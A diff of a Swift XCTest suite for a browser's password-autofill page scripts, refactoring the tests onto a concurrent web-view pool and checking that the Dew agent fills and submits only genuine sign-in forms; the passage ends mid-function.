@@ -8,11 +8,14 @@ import XCTest
 /// https base URL.
 @MainActor
 final class PasswordsPageScriptDOMTests: XCTestCase {
-  final class Recorder: NSObject, WKScriptMessageHandler {
+  @MainActor
+  final class Recorder {
     var messages: [(body: [String: Any], isMainFrame: Bool)] = []
     /// Reporting frame by its token, matching CEF's exact-frame private IPC (never relaying via `postMessage`).
     var frames: [String: WKFrameInfo] = [:]
-    func userContentController(_ controller: WKUserContentController, didReceive message: WKScriptMessage) {
+    let waiters = DOMWaiters()
+
+    func receive(_ message: WKScriptMessage) {
       guard let envelope = message.body as? [String: Any], envelope["name"] as? String == PasswordsPageScript.messageName,
             let body = envelope["body"] as? String,
             let object = (try? JSONSerialization.jsonObject(with: Data(body.utf8))) as? [String: Any] else { return }
@@ -24,19 +27,27 @@ final class PasswordsPageScriptDOMTests: XCTestCase {
           frames[token] = message.frameInfo
         }
       }
+      waiters.notify()
     }
     func last(_ type: String) -> [String: Any]? { messages.last { $0.body["type"] as? String == type }?.body }
     func all(_ type: String) -> [(body: [String: Any], isMainFrame: Bool)] { messages.filter { $0.body["type"] as? String == type } }
   }
 
-  final class LoadWaiter: NSObject, WKNavigationDelegate {
-    var done = false
-    func webView(_ webView: WKWebView, didFinish navigation: WKNavigation!) { done = true }
-  }
+  private nonisolated static let pool = DOMTestWebViewPool.shared
+  private static let viewFrame = CGRect(x: 0, y: 0, width: 800, height: 600)
+  private static let baseURL = URL(string: "https://login.example.com/")!
 
-  private var webView: WKWebView!
+  private var host: DOMTestWebView?
+  private var webView: WKWebView! { host?.webView }
   private var recorder: Recorder!
-  private var waiter: LoadWaiter!
+
+  override func tearDown() async throws {
+    if let host {
+      Self.pool.checkin(host)
+      self.host = nil
+    }
+    recorder = nil
+  }
 
   /// The bridge stand-in. It also keeps, for the tests of late fields, each message's type and time (`__posted`) and how
   /// many observers the page built (`__moBuilt`), how often they were called (`__moCalls`) and how many field scans
@@ -73,21 +84,11 @@ final class PasswordsPageScriptDOMTests: XCTestCase {
   /// Which scripts a frame gets, injected as the CEF engine evaluates them (`PageScriptInjection`: the shared detector
   /// once, then each script), or `passwordsAsOneScript`: `PasswordsPageScript.source`, the detector and the login
   /// script as one string, as an engine that doesn't share preludes runs it.
-  enum Scripts { case passwords, autofill, passwordsThenAutofill, autofillThenPasswords, passwordsAsOneScript }
+  enum Scripts: Sendable { case passwords, autofill, passwordsThenAutofill, autofillThenPasswords, passwordsAsOneScript }
 
-  /// `broken`: these scripts' own sources are replaced by a syntax error (`PageScriptInjection`). Each evaluation also
-  /// notes its name in `window.__evaluated` first. `native`: the page runs patch 0026's native path, its engine
-  /// played by `PageScriptInjection.nativeFormSignalStandIn`.
-  private func load(_ body: String, scripts: Scripts = .passwords, broken: Set<String> = [], native: Bool = false,
-                    doctype: Bool = true) async throws {
-    let configuration = WKWebViewConfiguration()
-    recorder = Recorder()
-    configuration.userContentController.add(recorder, name: "dew")
-    configuration.userContentController.addUserScript(WKUserScript(source: Self.shim, injectionTime: .atDocumentStart, forMainFrameOnly: false))
-    if native {
-      configuration.userContentController.addUserScript(WKUserScript(source: PageScriptInjection.nativeFormSignalStandIn,
-                                                                     injectionTime: .atDocumentStart, forMainFrameOnly: false))
-    }
+  private static func scriptSources(scripts: Scripts, broken: Set<String>, native: Bool) -> [String] {
+    var sources = [Self.shim]
+    if native { sources.append(PageScriptInjection.nativeFormSignalStandIn) }
     let passwords = PasswordsPageScript.userScript, autofill = AutofillPageScript.userScript
     let userScripts: [UserScript] = switch scripts {
     case .passwords, .passwordsAsOneScript: [passwords]
@@ -95,45 +96,123 @@ final class PasswordsPageScriptDOMTests: XCTestCase {
     case .passwordsThenAutofill: [passwords, autofill]
     case .autofillThenPasswords: [autofill, passwords]
     }
-    let sources: [String] = scripts == .passwordsAsOneScript
-      ? ["(window.__evaluated = window.__evaluated || []).push('one script');\n" + PasswordsPageScript.source]
-      : PageScriptInjection.evaluations(userScripts, broken: broken).map {
+    if scripts == .passwordsAsOneScript {
+      sources.append("(window.__evaluated = window.__evaluated || []).push('one script');\n" + PasswordsPageScript.source)
+    } else {
+      sources += PageScriptInjection.evaluations(userScripts, broken: broken).map {
         "(window.__evaluated = window.__evaluated || []).push('\($0.name)');\n" + $0.source
       }
-    for source in sources {
-      configuration.userContentController.addUserScript(WKUserScript(source: source, injectionTime: .atDocumentStart, forMainFrameOnly: false))
     }
-    webView = WKWebView(frame: CGRect(x: 0, y: 0, width: 800, height: 600), configuration: configuration)
-    waiter = LoadWaiter()
-    webView.navigationDelegate = waiter
-    webView.loadHTMLString("\(doctype ? "<!doctype html>" : "")<html><body>\(body)</body></html>", baseURL: URL(string: "https://login.example.com/")!)
-    try await until { self.waiter.done }
-    try await Task.sleep(for: .milliseconds(100))
+    return sources
   }
 
-  private func until(timeout: TimeInterval = 5, _ condition: () -> Bool) async throws {
-    let deadline = Date().addingTimeInterval(timeout)
-    while !condition() {
-      guard Date() < deadline else {
-        struct Timeout: Error, CustomStringConvertible { var description: String }
-        throw Timeout(description: "timed out; messages: \((recorder?.messages ?? []).map { "\($0.body["type"] ?? "?")\($0.isMainFrame ? "" : "(sub)")" })")
-      }
-      try await Task.sleep(for: .milliseconds(20))
+  private static func withLoadedPage<T>(_ body: String, scripts: Scripts = .passwords, broken: Set<String> = [], native: Bool = false,
+                                        doctype: Bool = true, _ run: (DOMTestWebView, Recorder) async throws -> T) async throws -> T {
+    let sources = Self.scriptSources(scripts: scripts, broken: broken, native: native)
+    return try await Self.pool.withView(frame: Self.viewFrame, preferredSources: sources) { view in
+      let recorder = Recorder()
+      try await view.load(html: "\(doctype ? "<!doctype html>" : "")<html><body>\(body)</body></html>",
+                          baseURL: Self.baseURL,
+                          frame: Self.viewFrame,
+                          sources: sources,
+                          receiver: { recorder.receive($0) })
+      return try await run(view, recorder)
     }
+  }
+
+  @MainActor
+  private final class PageSession {
+    let view: DOMTestWebView
+    let recorder: Recorder
+    var webView: WKWebView { view.webView }
+
+    init(view: DOMTestWebView, recorder: Recorder) {
+      self.view = view
+      self.recorder = recorder
+    }
+
+    func until(timeout: TimeInterval = 5, _ condition: @escaping @MainActor () -> Bool) async throws {
+      try await recorder.waiters.wait(timeout: timeout, describeTimeout: { [weak self] in
+        "timed out; messages: \((self?.recorder.messages ?? []).map { "\($0.body["type"] ?? "?")\($0.isMainFrame ? "" : "(sub)")" })"
+      }, condition)
+    }
+
+    @discardableResult
+    func js(_ script: String) async throws -> Any? {
+      try await view.evalJS(script)
+    }
+
+    func evaluated() async throws -> [String] {
+      try await js("window.__evaluated || []") as? [String] ?? []
+    }
+
+    func dispatch(_ payload: PasswordsPageScript.DispatchPayload) async throws {
+      if !payload.token.isEmpty, let frame = recorder.frames[payload.token] {
+        _ = try await view.evalJS(PasswordsPageScript.dispatchScript(payload) + " 0", in: frame)
+        try await view.flushMessages(in: frame)
+      } else {
+        try await js(PasswordsPageScript.dispatchScript(payload) + " 0")
+        try await view.flushMessages()
+      }
+    }
+  }
+
+  private static func scenario(
+    _ body: String,
+    scripts: Scripts = .passwords,
+    broken: Set<String> = [],
+    native: Bool = false,
+    doctype: Bool = true,
+    _ work: @escaping @MainActor @Sendable (PageSession) async throws -> Void
+  ) -> @MainActor @Sendable () async throws -> Void {
+    {
+      try await Self.withLoadedPage(body, scripts: scripts, broken: broken, native: native, doctype: doctype) { view, rec in
+        try await work(PageSession(view: view, recorder: rec))
+      }
+    }
+  }
+
+  /// `broken`: these scripts' own sources are replaced by a syntax error (`PageScriptInjection`). Each evaluation also
+  /// notes its name in `window.__evaluated` first. `native`: the page runs patch 0026's native path, its engine
+  /// played by `PageScriptInjection.nativeFormSignalStandIn`.
+  private func load(_ body: String, scripts: Scripts = .passwords, broken: Set<String> = [], native: Bool = false,
+                    doctype: Bool = true) async throws {
+    let sources = Self.scriptSources(scripts: scripts, broken: broken, native: native)
+    if let existing = host, (!existing.isHealthy || existing.usedInWindow) {
+      Self.pool.checkin(existing)
+      host = nil
+    }
+    if host == nil {
+      host = await Self.pool.checkout(frame: Self.viewFrame, preferredSources: sources)
+    }
+    let recorder = Recorder()
+    self.recorder = recorder
+    try await host!.load(html: "\(doctype ? "<!doctype html>" : "")<html><body>\(body)</body></html>",
+                         baseURL: Self.baseURL,
+                         frame: Self.viewFrame,
+                         sources: sources,
+                         receiver: { recorder.receive($0) })
+  }
+
+  private func until(timeout: TimeInterval = 5, _ condition: @escaping @MainActor () -> Bool) async throws {
+    try await recorder.waiters.wait(timeout: timeout, describeTimeout: {
+      "timed out; messages: \((self.recorder?.messages ?? []).map { "\($0.body["type"] ?? "?")\($0.isMainFrame ? "" : "(sub)")" })"
+    }, condition)
   }
 
   @discardableResult
   private func js(_ script: String) async throws -> Any? {
-    try await webView.evaluateJavaScript(script)
+    try await host!.evalJS(script)
   }
 
   private func dispatch(_ payload: PasswordsPageScript.DispatchPayload) async throws {
     if !payload.token.isEmpty, let frame = recorder.frames[payload.token] {
-      _ = try await webView.evaluateJavaScript(PasswordsPageScript.dispatchScript(payload) + " 0", in: frame, contentWorld: .page)
+      _ = try await host!.evalJS(PasswordsPageScript.dispatchScript(payload) + " 0", in: frame)
+      try await host!.flushMessages(in: frame)
     } else {
       try await js(PasswordsPageScript.dispatchScript(payload) + " 0")
+      try await host!.flushMessages()
     }
-    try await Task.sleep(for: .milliseconds(50))
   }
 
   private static let loginForm = """
@@ -298,7 +377,7 @@ final class PasswordsPageScriptDOMTests: XCTestCase {
   /// Dew presses only a button that signs in; a sign-up, an email change or a delete is never filled or sent (each
   /// reproduced on these forms).
   func testDewAgentFillsAndSendsOnlyASignIn() async throws {
-    struct Row { var name: String; var form: String; var focus: String?; var filled: Bool; var sent: Bool; var button: String? }
+    struct Row: Sendable { var name: String; var form: String; var focus: String?; var filled: Bool; var sent: Bool; var button: String? }
     let rows = [
       Row(name: "a sign-in", form: """
         <form id="f" action="javascript:void(0)"><input id="u" type="email" autocomplete="username">
@@ -335,30 +414,45 @@ final class PasswordsPageScriptDOMTests: XCTestCase {
         <input id="p" type="password" autocomplete="current-password"><button type="submit">Sign in to delete your account</button></form>
         """, focus: nil, filled: true, sent: false, button: "Sign in to delete your account"),
     ]
-    for row in rows {
-      try await load(row.form)
-      if let focus = row.focus {
-        try await js("document.getElementById('\(focus)').focus(); 0")
-        try await Task.sleep(for: .milliseconds(50))
+    struct RowOutcome: Sendable {
+      var value: String?
+      var notLogin: Bool
+      var sent: Int?
+      var submitted: Bool
+      var button: String?
+    }
+    let outcomes = try await DOMTestWebViewPool.runConcurrently(rows) { row in
+      try await Self.withLoadedPage(row.form) { view, _ in
+        if let focus = row.focus {
+          try await view.evalJS("document.getElementById('\(focus)').focus(); 0")
+          try await Task.sleep(for: .milliseconds(50))
+        }
+        try await view.evalJS("window.__sent = 0; document.getElementById('f').addEventListener('submit', function () { window.__sent++; }); 0")
+        let rawStream = try await view.evalJS(PasswordsPageScript.agentStreamScript) as? String
+        let stream = try XCTUnwrap(rawStream, row.name)
+        let answer = try await view.evalJS(PasswordsPageScript.dispatchScript(.agentFill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
+                                                                                         token: "", streamToken: stream, username: "octo@example.com", password: "hunter2"))) as? [String: Any]
+        // Dew's press comes a moment after the fill, on a timer an off-screen view may hold back.
+        if row.sent {
+          let deadline = Date().addingTimeInterval(3)
+          while (try await view.evalJS("window.__sent") as? Int ?? 0) < 1, Date() < deadline { try await Task.sleep(for: .milliseconds(50)) }
+        }
+        try await Task.sleep(for: .milliseconds(400))
+        let value = try await view.evalJS("document.getElementById('p').value") as? String
+        let sent = try await view.evalJS("window.__sent") as? Int
+        return RowOutcome(value: value,
+                          notLogin: answer?["notLogin"] as? Bool ?? false,
+                          sent: sent,
+                          submitted: answer?["submitted"] as? Bool ?? false,
+                          button: answer?["button"] as? String)
       }
-      try await js("window.__sent = 0; document.getElementById('f').addEventListener('submit', function () { window.__sent++; }); 0")
-      let rawStream = try await js(PasswordsPageScript.agentStreamScript) as? String
-      let stream = try XCTUnwrap(rawStream, row.name)
-      let answer = try await js(PasswordsPageScript.dispatchScript(.agentFill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
-                                                                               token: "", streamToken: stream, username: "octo@example.com", password: "hunter2"))) as? [String: Any]
-      // Dew's press comes a moment after the fill, on a timer an off-screen view may hold back.
-      if row.sent {
-        let deadline = Date().addingTimeInterval(3)
-        while (try await js("window.__sent") as? Int ?? 0) < 1, Date() < deadline { try await Task.sleep(for: .milliseconds(50)) }
-      }
-      try await Task.sleep(for: .milliseconds(400))
-      let value = try await js("document.getElementById('p').value") as? String
-      XCTAssertEqual(value == "hunter2", row.filled, "\(row.name): filled")
-      XCTAssertEqual(answer?["notLogin"] as? Bool ?? false, !row.filled, "\(row.name): told it's not a sign-in")
-      let sent = try await js("window.__sent") as? Int
-      XCTAssertEqual(sent == 1, row.sent, "\(row.name): sent")
-      XCTAssertEqual(answer?["submitted"] as? Bool ?? false, row.sent, "\(row.name): says whether it sent it")
-      if row.filled { XCTAssertEqual(answer?["button"] as? String, row.button ?? "Sign in", "\(row.name): the button") }
+    }
+    for (row, outcome) in zip(rows, outcomes) {
+      XCTAssertEqual(outcome.value == "hunter2", row.filled, "\(row.name): filled")
+      XCTAssertEqual(outcome.notLogin, !row.filled, "\(row.name): told it's not a sign-in")
+      XCTAssertEqual(outcome.sent == 1, row.sent, "\(row.name): sent")
+      XCTAssertEqual(outcome.submitted, row.sent, "\(row.name): says whether it sent it")
+      if row.filled { XCTAssertEqual(outcome.button, row.button ?? "Sign in", "\(row.name): the button") }
     }
   }
 
@@ -469,29 +563,54 @@ final class PasswordsPageScriptDOMTests: XCTestCase {
           username: "octo@example.com", password: "hunter2", codeValue: "", sent: false,
           answer: ["user": true, "pass": true, "submitted": false, "codeKind": "phone"]),
     ]
-    for row in rows {
-      try await load(row.page)
-      try await js("window.__sent = 0; document.getElementById('f').addEventListener('submit', function () { window.__sent++; }); 0")
-      let rawStream = try await js(PasswordsPageScript.agentStreamScript) as? String
-      let stream = try XCTUnwrap(rawStream, row.name)
-      let raw = try await js(PasswordsPageScript.dispatchScript(.agentFill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
-                                                                            token: "", streamToken: stream, username: row.username, password: row.password, code: row.code)))
-      let answer = try XCTUnwrap(raw as? [String: Any], row.name)
+    struct RowOutcome: Sendable {
+      var answerData: Data
+      var codeValue: String?
+      var sent: Int?
+      var password: String?
+    }
+    struct RowInput: Sendable {
+      var name: String
+      var page: String
+      var username: String?
+      var password: String?
+      var code: String?
+      var expectSent: Bool
+      var checkPassword: Bool
+    }
+    let inputs = rows.map {
+      RowInput(name: $0.name, page: $0.page, username: $0.username, password: $0.password, code: $0.code,
+               expectSent: $0.sent, checkPassword: $0.password == nil && $0.answer["needsAllow"] != nil)
+    }
+    let outcomes = try await DOMTestWebViewPool.runConcurrently(inputs) { input in
+      try await Self.withLoadedPage(input.page) { view, _ in
+        try await view.evalJS("window.__sent = 0; document.getElementById('f').addEventListener('submit', function () { window.__sent++; }); 0")
+        let rawStream = try await view.evalJS(PasswordsPageScript.agentStreamScript) as? String
+        let stream = try XCTUnwrap(rawStream, input.name)
+        let raw = try await view.evalJS(PasswordsPageScript.dispatchScript(.agentFill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
+                                                                                      token: "", streamToken: stream, username: input.username, password: input.password, code: input.code)))
+        let answer = try XCTUnwrap(raw as? [String: Any], input.name)
+        let answerData = try JSONSerialization.data(withJSONObject: answer)
+        if input.expectSent {
+          let deadline = Date().addingTimeInterval(3)
+          while (try await view.evalJS("window.__sent") as? Int ?? 0) < 1, Date() < deadline { try await Task.sleep(for: .milliseconds(50)) }
+        }
+        try await Task.sleep(for: .milliseconds(300))
+        let codeValue = try await view.evalJS("document.getElementById('c').value") as? String
+        let sent = try await view.evalJS("window.__sent") as? Int
+        let pwd = input.checkPassword ? (try await view.evalJS("document.getElementById('p').value") as? String) : nil
+        return RowOutcome(answerData: answerData, codeValue: codeValue, sent: sent, password: pwd)
+      }
+    }
+    for (row, outcome) in zip(rows, outcomes) {
+      let answer = try XCTUnwrap(try JSONSerialization.jsonObject(with: outcome.answerData) as? [String: Any], row.name)
       for (key, value) in row.answer {
-        XCTAssertTrue((answer[key] as? NSObject)?.isEqual(value.base as AnyObject) == true, "\(row.name): \(key) in \(answer)")
+        XCTAssertEqual((answer[key] as? NSObject)?.isEqual(value.base as AnyObject), true, "\(row.name): \(key) in \(answer)")
       }
-      if row.sent {
-        let deadline = Date().addingTimeInterval(3)
-        while (try await js("window.__sent") as? Int ?? 0) < 1, Date() < deadline { try await Task.sleep(for: .milliseconds(50)) }
-      }
-      try await Task.sleep(for: .milliseconds(300))
-      let codeValue = try await js("document.getElementById('c').value") as? String
-      XCTAssertEqual(codeValue, row.codeValue, "\(row.name): the code box")
-      let sent = try await js("window.__sent") as? Int
-      XCTAssertEqual(sent == 1, row.sent, "\(row.name): sent")
+      XCTAssertEqual(outcome.codeValue, row.codeValue, "\(row.name): the code box")
+      XCTAssertEqual(outcome.sent == 1, row.sent, "\(row.name): sent")
       if row.password == nil, row.answer["needsAllow"] != nil {
-        let password = try await js("document.getElementById('p').value") as? String
-        XCTAssertEqual(password, "", "\(row.name): nothing filled")
+        XCTAssertEqual(outcome.password, "", "\(row.name): nothing filled")
       }
     }
   }
@@ -596,10 +715,11 @@ final class PasswordsPageScriptDOMTests: XCTestCase {
     let token = try XCTUnwrap(recorder.last("focus")?["token"] as? String)
 
     // A real (trusted) ↓ key, delivered to the web view in a key window.
+    host?.markUsedInWindow()
     let window = NSWindow(contentRect: CGRect(x: 0, y: 0, width: 800, height: 600), styleMask: [.titled], backing: .buffered, defer: false)
     window.contentView = webView
     window.makeKeyAndOrderFront(nil)
-    defer { window.orderOut(nil) }
+    defer { window.orderOut(nil); window.contentView = nil }
     window.makeFirstResponder(webView)
     try await js("document.getElementById('p').focus(); 0")
     func pressDown() throws {
@@ -627,10 +747,11 @@ final class PasswordsPageScriptDOMTests: XCTestCase {
     try await js("document.getElementById('p').value = 'prefilled'; document.getElementById('u').focus(); 0")
     try await until { self.recorder.last("focus")?["field"] as? String == "username" }
     let token = try XCTUnwrap(recorder.last("focus")?["token"] as? String)
+    host?.markUsedInWindow()
     let window = NSWindow(contentRect: CGRect(x: 0, y: 0, width: 800, height: 600), styleMask: [.titled], backing: .buffered, defer: false)
     window.contentView = webView
     window.makeKeyAndOrderFront(nil)
-    defer { window.orderOut(nil) }
+    defer { window.orderOut(nil); window.contentView = nil }
     window.makeFirstResponder(webView)
     try await js("document.getElementById('u').focus(); 0")
     try await dispatch(.list(origin: "https://login.example.com", token: token, showing: true, highlighted: true))
@@ -851,6 +972,7 @@ final class PasswordsPageScriptDOMTests: XCTestCase {
   /// An app that draws its sign-in after load, with no click: the key button is lit (`fields`) before any focus.
   func testALoginDrawnAfterLoadIsFoundWithNoInteraction() async throws {
     try await load("<div id='app'></div>")
+    try await PageScriptInjection.drainPage(webView, ms: 100)
     XCTAssertNil(recorder.last("fields"))
     try await js("document.getElementById('app').innerHTML = \(Self.literal(Self.loginForm)); 0")
     try await until(timeout: 3) { self.recorder.last("fields") != nil }
@@ -903,6 +1025,7 @@ final class PasswordsPageScriptDOMTests: XCTestCase {
     try await until(timeout: 3) { self.recorder.last("fields") != nil }
 
     try await load("<div id='box' style='display:none'>\(Self.loginForm)</div><div id='noise'></div>")
+    try await PageScriptInjection.drainPage(webView, ms: 100)
     XCTAssertNil(recorder.last("fields"), "a hidden sign-in isn't one yet")
     try await js("""
       document.getElementById('box').style.display = 'block';
@@ -938,34 +1061,47 @@ final class PasswordsPageScriptDOMTests: XCTestCase {
   /// the login script's own observer before. The address / card script alone lets go of the page for 100 ms after each
   /// change it sees: about ten calls a second at most.
   func testABusyPageWithoutFieldsPaysForOneWatch() async throws {
-    for order in [Scripts.passwordsThenAutofill, .autofillThenPasswords, .autofill] {
-      try await load("<div id='noise'></div>", scripts: order)
-      let built = try await js("window.__moBuilt") as? Int
-      XCTAssertEqual(built, 1, "one observer (\(order))")
-      try await js("""
-        window.__calls0 = window.__moCalls; window.__scans0 = window.__scans; window.__changes = 0;
-        window.__noise = setInterval(function () {
-          var n = document.getElementById('noise'); n.appendChild(document.createElement('span')); window.__changes++;
-          if (n.childNodes.length > 20) n.textContent = '';
-        }, 4); 0
-        """)
-      try await Task.sleep(for: .seconds(1))
-      try await js("clearInterval(window.__noise); 0")
-      let callsValue = try await js("window.__moCalls - window.__calls0") as? Int
-      let calls = try XCTUnwrap(callsValue)
-      let changesValue = try await js("window.__changes") as? Int
-      let changes = try XCTUnwrap(changesValue)
+    let orders: [Scripts] = [.passwordsThenAutofill, .autofillThenPasswords, .autofill]
+    struct OrderOutcome: Sendable {
+      var built: Int?
+      var calls: Int
+      var changes: Int
+      var scans: Int
+      var hadFields: Bool
+    }
+    let outcomes = try await DOMTestWebViewPool.runConcurrently(orders) { order in
+      try await Self.withLoadedPage("<div id='noise'></div>", scripts: order) { view, recorder in
+        let built = try await view.evalJS("window.__moBuilt") as? Int
+        try await view.evalJS("""
+          window.__calls0 = window.__moCalls; window.__scans0 = window.__scans; window.__changes = 0;
+          window.__noise = setInterval(function () {
+            var n = document.getElementById('noise'); n.appendChild(document.createElement('span')); window.__changes++;
+            if (n.childNodes.length > 20) n.textContent = '';
+          }, 4); 0
+          """)
+        try await Task.sleep(for: .seconds(1))
+        try await view.evalJS("clearInterval(window.__noise); 0")
+        let rawCalls = try await view.evalJS("window.__moCalls - window.__calls0") as? Int
+        let rawChanges = try await view.evalJS("window.__changes") as? Int
+        let rawScans = try await view.evalJS("window.__scans - window.__scans0") as? Int
+        let calls = try XCTUnwrap(rawCalls)
+        let changes = try XCTUnwrap(rawChanges)
+        let scans = try XCTUnwrap(rawScans)
+        return OrderOutcome(built: built, calls: calls, changes: changes, scans: scans, hadFields: recorder.last("fields") != nil)
+      }
+    }
+    for (order, outcome) in zip(orders, outcomes) {
+      XCTAssertEqual(outcome.built, 1, "one observer (\(order))")
       if order == .autofill {
-        XCTAssertLessThanOrEqual(calls, 21, "\(changes) changes in a second, \(calls) calls (\(order))")
+        XCTAssertLessThanOrEqual(outcome.calls, 21, "\(outcome.changes) changes in a second, \(outcome.calls) calls (\(order))")
       } else {
         // The test page's timer may run far less often than every 4 ms (an offscreen web view): count against the
         // changes it made, not the clock.
-        XCTAssertGreaterThanOrEqual(calls, changes, "the login script's watch never rests: every change is seen (\(order))")
-        XCTAssertLessThanOrEqual(calls, changes + 1, "at most one call per change (\(order))")
+        XCTAssertGreaterThanOrEqual(outcome.calls, outcome.changes, "the login script's watch never rests: every change is seen (\(order))")
+        XCTAssertLessThanOrEqual(outcome.calls, outcome.changes + 1, "at most one call per change (\(order))")
       }
-      let scansValue = try await js("window.__scans - window.__scans0") as? Int
-      XCTAssertEqual(try XCTUnwrap(scansValue), 0, "no field scan on a page without fields (\(order))")
-      XCTAssertNil(recorder.last("fields"))
+      XCTAssertEqual(outcome.scans, 0, "no field scan on a page without fields (\(order))")
+      XCTAssertFalse(outcome.hadFields)
     }
   }
 
@@ -1068,18 +1204,19 @@ final class PasswordsPageScriptDOMTests: XCTestCase {
 
   /// A sign-in the page draws and fills in itself (never focused), then takes away with `removal`, JS run in the task
   /// that drew it with `a` as the sign-in's holder. "DUE" instead starts a page timer first, makes it due, then draws.
-  private func saveOfASelfFilledSignIn(native: Bool, takenAwayBy removal: String) async throws -> Bool {
-    try await load("<div id='app'></div><div id='noise'></div>", native: native)
-    let draw = """
-      a.innerHTML = \(Self.literal(Self.loginForm));
-      document.getElementById('u').value = 'pre'; document.getElementById('p').value = 'filled';
-      """
-    let task = removal == "DUE"
-      ? "setTimeout(function () { a.textContent = ''; }, 1); var t = performance.now(); while (performance.now() - t < 20) {}\n\(draw)"
-      : "\(draw)\n\(removal)"
-    try await js("setTimeout(function () { var a = document.getElementById('app');\n\(task)\n}, 10); 0")
-    do { try await until(timeout: 1.5) { self.recorder.last("submit") != nil } } catch { return false }
-    return recorder.last("submit")?["password"] as? String == "filled"
+  private static func saveOfASelfFilledSignIn(native: Bool, takenAwayBy removal: String) async throws -> Bool {
+    try await Self.withLoadedPage("<div id='app'></div><div id='noise'></div>", native: native) { view, recorder in
+      let draw = """
+        a.innerHTML = \(Self.literal(Self.loginForm));
+        document.getElementById('u').value = 'pre'; document.getElementById('p').value = 'filled';
+        """
+      let task = removal == "DUE"
+        ? "setTimeout(function () { a.textContent = ''; }, 1); var t = performance.now(); while (performance.now() - t < 20) {}\n\(draw)"
+        : "\(draw)\n\(removal)"
+      try await view.evalJS("setTimeout(function () { var a = document.getElementById('app');\n\(task)\n}, 10); 0")
+      let got = await recorder.waiters.waitBool(within: 1.5) { recorder.last("submit") != nil }
+      return got && recorder.last("submit")?["password"] as? String == "filled"
+    }
   }
 
   /// ACCEPTED MISSES (docs/engine-cef-patches/pending/0026-COVERAGE.md). A sign-in the page fills in
@@ -1097,10 +1234,11 @@ final class PasswordsPageScriptDOMTests: XCTestCase {
   /// accepted.
   func testASelfFilledSignInTakenAwayInAMicrotaskIsSavedByDesignBButIsTheNativePathsAcceptedMiss() async throws {
     let removal = "queueMicrotask(function () { a.textContent = ''; });"
-    let designB = try await saveOfASelfFilledSignIn(native: false, takenAwayBy: removal)
-    XCTAssertTrue(designB, "design B saves it")
-    let native = try await saveOfASelfFilledSignIn(native: true, takenAwayBy: removal)
-    XCTAssertFalse(native, "accepted miss (microtask removal); an engine wake as a microtask would save it")
+    async let designB = Self.saveOfASelfFilledSignIn(native: false, takenAwayBy: removal)
+    async let native = Self.saveOfASelfFilledSignIn(native: true, takenAwayBy: removal)
+    let (designBResult, nativeResult) = try await (designB, native)
+    XCTAssertTrue(designBResult, "design B saves it")
+    XCTAssertFalse(nativeResult, "accepted miss (microtask removal); an engine wake as a microtask would save it")
   }
 
   /// See the test above: the accepted miss of a zero-delay page timer (and one already due) ahead of the wake.
@@ -1108,11 +1246,18 @@ final class PasswordsPageScriptDOMTests: XCTestCase {
   /// engines with patch 0026 (one E2E run each) the engine's wake ran first and both were saved; Blink doesn't promise
   /// that order, so it stays an accepted possible miss.
   func testASelfFilledSignInTakenAwayByAZeroDelayTimerIsSavedByDesignBButIsTheNativePathsAcceptedMiss() async throws {
-    for removal in ["setTimeout(function () { a.textContent = ''; }, 0);", "DUE"] {
-      let designB = try await saveOfASelfFilledSignIn(native: false, takenAwayBy: removal)
-      XCTAssertTrue(designB, "design B saves it (\(removal))")
-      let native = try await saveOfASelfFilledSignIn(native: true, takenAwayBy: removal)
-      XCTAssertFalse(native, "accepted miss (\(removal)); an engine wake as a microtask would save it")
+    let removals = ["setTimeout(function () { a.textContent = ''; }, 0);", "DUE"]
+    struct CaseItem: Sendable { var removal: String; var native: Bool }
+    let items = removals.flatMap { r in [CaseItem(removal: r, native: false), CaseItem(removal: r, native: true)] }
+    let results = try await DOMTestWebViewPool.runConcurrently(items) { item in
+      try await Self.saveOfASelfFilledSignIn(native: item.native, takenAwayBy: item.removal)
+    }
+    for (item, saved) in zip(items, results) {
+      if item.native {
+        XCTAssertFalse(saved, "accepted miss (\(item.removal)); an engine wake as a microtask would save it")
+      } else {
+        XCTAssertTrue(saved, "design B saves it (\(item.removal))")
+      }
     }
   }
 
@@ -1133,34 +1278,63 @@ final class PasswordsPageScriptDOMTests: XCTestCase {
   /// An idle frame on the native path builds no page-wide observer (only the login script's narrow `type` one, which a
   /// page churning spans never calls) and scans nothing; a sign-in drawn later is still found, by the engine's wake.
   func testTheNativePathDropsThePageWideObserverAndStillFindsALateSignIn() async throws {
-    for order in [Scripts.passwords, .passwordsThenAutofill, .autofillThenPasswords] {
-      try await load("<div id='app'></div><div id='noise'></div>", scripts: order, native: true)
-      let idle = try await stats()
-      XCTAssertEqual(idle["native"] as? Bool, true, "\(order)")
-      XCTAssertEqual(idle["built"] as? Bool, false, "no page-wide observer built (\(order))")
-      XCTAssertEqual(idle["observing"] as? Bool, false, "\(order)")
-      XCTAssertGreaterThanOrEqual(idle["engineWakes"] as? Int ?? 0, 1, "the DOMContentLoaded wake (\(order))")
-      let built = try await js("window.__moBuilt") as? Int
-      XCTAssertEqual(built, 1, "only the type observer (\(order))")
-      try await js("""
-        window.__calls0 = window.__moCalls; window.__scans0 = window.__scans; window.__changes = 0;
-        window.__noise = setInterval(function () {
-          var n = document.getElementById('noise'); n.appendChild(document.createElement('span')); window.__changes++;
-          if (n.childNodes.length > 20) n.textContent = '';
-        }, 4); 0
-        """)
-      try await Task.sleep(for: .milliseconds(500))
-      try await js("clearInterval(window.__noise); 0")
-      let calls = try await js("window.__moCalls - window.__calls0") as? Int
-      XCTAssertEqual(calls, 0, "a busy page without fields costs no observer call (\(order))")
-      let scans = try await js("window.__scans - window.__scans0") as? Int
-      XCTAssertEqual(scans, 0, "and no field scan (\(order))")
-      XCTAssertNil(recorder.last("fields"))
-
-      try await js("document.getElementById('app').innerHTML = \(Self.literal(Self.loginForm)); 0")
-      try await until(timeout: 3) { self.recorder.last("fields") != nil }
-      XCTAssertEqual(recorder.last("fields")?["hasPassword"] as? Bool, true, "\(order)")
-      XCTAssertNil(recorder.last("focus"), "no interaction (\(order))")
+    let orders: [Scripts] = [.passwords, .passwordsThenAutofill, .autofillThenPasswords]
+    struct OrderOutcome: Sendable {
+      var native: Bool?
+      var built: Bool?
+      var observing: Bool?
+      var engineWakes: Int
+      var moBuilt: Int?
+      var calls: Int?
+      var scans: Int?
+      var hadFieldsBefore: Bool
+      var hasPasswordAfter: Bool?
+      var hadFocusAfter: Bool
+    }
+    let outcomes = try await DOMTestWebViewPool.runConcurrently(orders) { order in
